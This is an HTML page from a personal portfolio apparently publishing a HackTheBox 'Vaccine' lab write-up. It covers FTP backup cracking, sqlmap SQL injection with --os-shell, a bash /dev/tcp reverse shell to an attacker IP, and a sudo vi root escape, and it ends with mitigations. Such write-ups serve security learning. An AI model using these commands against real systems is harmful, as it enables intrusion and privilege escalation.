@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Vaccine">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2026-02-21">
+    <meta name="machine-tags" content="nmap, ftp, zip2john, hashcat, sqli, sqlmap, postgresql, sudo, vi">
+    <meta name="machine-description" content="Starting Point Tier 2. A cracked backup leaks the login hash, SQLi gives a postgres shell, and sudo vi escapes to root.">
+    <title>exo-exe // Vaccine</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Vaccine</h1>
+                    <p class="post-subtitle">Anonymous FTP backup to admin creds, sqlmap os-shell, then sudo vi to root</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 21st February 2026</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, ftp, zip2john, hashcat, sqli, sqlmap, postgresql, sudo, vi</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>Anonymous FTP held a password-protected <code>backup.zip</code> with the site's source. Cracking the zip and the MD5 hash inside gave <code>admin:qwerty789</code>. The dashboard search was injectable, and sqlmap's <code>--os-shell</code> abused PostgreSQL to run commands as <code>postgres</code>. The database password was in <code>dashboard.php</code>, and <code>sudo -l</code> allowed <code>vi</code> as root, which can spawn a shell.</p>
+                    <h2>Enumeration</h2>
+                    <p>We can use Nmap to scan the network:</p>
+                    <pre><code>nmap -sC -sV [IP ADDRESS]
+</code></pre>
+                    <p>Three ports are open:</p>
+                    <table>
+                    <thead>
+                    <tr>
+                    <th style="text-align: right;">Port</th>
+                    <th>Service</th>
+                    <th>Version</th>
+                    </tr>
+                    </thead>
+                    <tbody>
+                    <tr>
+                    <td style="text-align: right;">21</td>
+                    <td>FTP</td>
+                    <td>vsftpd 3.0.3</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">22</td>
+                    <td>SSH</td>
+                    <td>OpenSSH 8.0p1</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">80</td>
+                    <td>HTTP</td>
+                    <td>Apache 2.4.41</td>
+                    </tr>
+                    </tbody>
+                    </table>
+                    <p>The default scripts also show that FTP allows <strong>anonymous login</strong> and has a file called <code>backup.zip</code>.</p>
+                    <h3>Anonymous FTP</h3>
+                    <p>We log in as <code>anonymous</code> with any password and download the file:</p>
+                    <pre><code>ftp [IP ADDRESS]
+Name: anonymous
+ftp&gt; get backup.zip
+</code></pre>
+                    <p>The archive is password protected, so we convert it to a hash John can work with and crack it against rockyou:</p>
+                    <pre><code>zip2john backup.zip &gt; backup.hash
+john backup.hash --wordlist=/usr/share/wordlists/rockyou.txt
+</code></pre>
+                    <p>The password is <code>741852963</code>. The zip contains <code>index.php</code> and <code>style.css</code>, the source of the website's login page.</p>
+                    <h3>Reading the login code</h3>
+                    <p><code>index.php</code> checks the login against hardcoded values. The username is <code>admin</code> and the password is compared as an MD5 hash:</p>
+                    <pre><code>if($_POST['username'] === 'admin' &amp;&amp; md5($_POST['password']) === &quot;2cb42f8734ea607eefed3b70af13bbd3&quot;)
+</code></pre>
+                    <p>Unsalted MD5 is quick to crack. Hashcat with rockyou gets it straight away:</p>
+                    <pre><code>hashcat -m 0 2cb42f8734ea607eefed3b70af13bbd3 /usr/share/wordlists/rockyou.txt
+</code></pre>
+                    <p>That gives <code>admin:qwerty789</code>.</p>
+                    <h2>Foothold</h2>
+                    <h3>SQL injection</h3>
+                    <p>Logging into the site with <code>admin:qwerty789</code> takes us to <code>dashboard.php</code>, a car catalogue with a search box. Searching changes the URL to <code>dashboard.php?search=</code>, so the search term is probably going into a database query.</p>
+                    <p>We use sqlmap to test it. The page needs a logged in session, so we pass our <code>PHPSESSID</code> cookie from the browser:</p>
+                    <pre><code>sqlmap -u &quot;http://[IP ADDRESS]/dashboard.php?search=a&quot; --cookie=&quot;PHPSESSID=[COOKIE]&quot;
+</code></pre>
+                    <p>sqlmap confirms the <code>search</code> parameter is injectable and that the backend is PostgreSQL.</p>
+                    <h3>Command execution</h3>
+                    <p>PostgreSQL can run system commands (through <code>COPY ... FROM PROGRAM</code>), and sqlmap can use that to give us a shell. Adding <code>--os-shell</code>:</p>
+                    <pre><code>sqlmap -u &quot;http://[IP ADDRESS]/dashboard.php?search=a&quot; --cookie=&quot;PHPSESSID=[COOKIE]&quot; --os-shell
+</code></pre>
+                    <p>The os-shell is slow and drops often, so we use it to send ourselves a proper reverse shell:</p>
+                    <pre><code>nc -lnvp 443
+os-shell&gt; bash -c &quot;bash -i &gt;&amp; /dev/tcp/[ATTACKER IP]/443 0&gt;&amp;1&quot;
+</code></pre>
+                    <p>We're now on the box as the <code>postgres</code> user, and we upgrade the shell:</p>
+                    <pre><code>python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+</code></pre>
+                    <p>The user flag is in the postgres home directory, <code>/var/lib/postgresql/user.txt</code>.</p>
+                    <h3>Finding the postgres password</h3>
+                    <p>We need postgres's password to check sudo rights. The web app has to connect to the database somehow, so we look at the dashboard's source:</p>
+                    <pre><code>cat /var/www/html/dashboard.php
+</code></pre>
+                    <pre><code>$conn = pg_connect(&quot;host=localhost port=5432 dbname=carsdb user=postgres password=P@s5w0rd!&quot;);
+</code></pre>
+                    <p>That gives us <code>postgres:P@s5w0rd!</code>, and it also means we can SSH in for a much more stable shell:</p>
+                    <pre><code>ssh postgres@[IP ADDRESS]
+</code></pre>
+                    <h2>Privilege Escalation</h2>
+                    <p>Checking sudo rights:</p>
+                    <pre><code>sudo -l
+User postgres may run the following commands on vaccine:
+    (ALL) /bin/vi /etc/postgresql/11/main/pg_hba.conf
+</code></pre>
+                    <p>We can run <code>vi</code> as root, but only to edit one specific file. That restriction doesn't help much, because <code>vi</code> can run shell commands from inside the editor. Whatever it runs inherits vi's privileges, which here are root's.</p>
+                    <p>We open the file with the exact command allowed by sudo:</p>
+                    <pre><code>sudo /bin/vi /etc/postgresql/11/main/pg_hba.conf
+</code></pre>
+                    <p>Then, inside vi, we set the shell and spawn it:</p>
+                    <pre><code>:set shell=/bin/sh
+:shell
+</code></pre>
+                    <p>That drops us into a root shell, and the root flag is in <code>/root/root.txt</code>.</p>
+                    <h2>Flags</h2>
+                    <p>user.txt and root.txt captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Backups are gold: one zip gave the whole login logic. sqlmap's <code>--os-shell</code> is unstable, so moving to a proper reverse shell and then SSH made the rest much easier. Any editor allowed through sudo is effectively a root shell.</p>
+                    <ul>
+                        <li>Disable anonymous FTP and never leave source backups on it.</li>
+                        <li>Hash passwords with a slow salted algorithm, not unsalted MD5.</li>
+                        <li>Use parameterised queries, and don't let the web app connect as the PostgreSQL superuser.</li>
+                        <li>Use <code>sudoedit</code> instead of allowing an editor like <code>vi</code> through sudo.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
